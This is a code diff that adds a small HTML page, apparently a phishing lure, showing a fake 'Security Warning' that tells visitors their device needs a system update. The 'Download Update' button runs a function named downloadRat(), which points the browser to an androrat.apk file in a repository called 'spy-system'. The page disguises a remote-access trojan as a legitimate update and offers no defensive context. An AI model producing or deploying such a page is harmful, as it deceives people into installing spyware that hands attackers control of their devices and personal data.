@@ -1,0 +1,25 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Security Check</title>
+    <style>
+        body { font-family: Arial; text-align: center; padding: 50px; }
+        .box { border: 2px solid #3498db; padding: 20px; border-radius: 10px; margin: 20px; }
+        h1 { color: #e74c3c; }
+        button { padding: 15px 30px; background: #2ecc71; color: white; border: none; border-radius: 5px; font-size: 16px; cursor: pointer; }
+    </style>
+</head>
+<body>
+    <div class="box">
+        <h1>⚠️ Security Warning</h1>
+        <p>Your device requires a system update to protect your data.</p>
+        <button onclick="downloadRat()">Download Update</button>
+    </div>
+
+    <script>
+        function downloadRat() {
+            window.location.href = 'https://raw.githubusercontent.com/wfst00001/spy-system/main/androrat.apk';
+        }
+    </script>
+</body>
+</html>
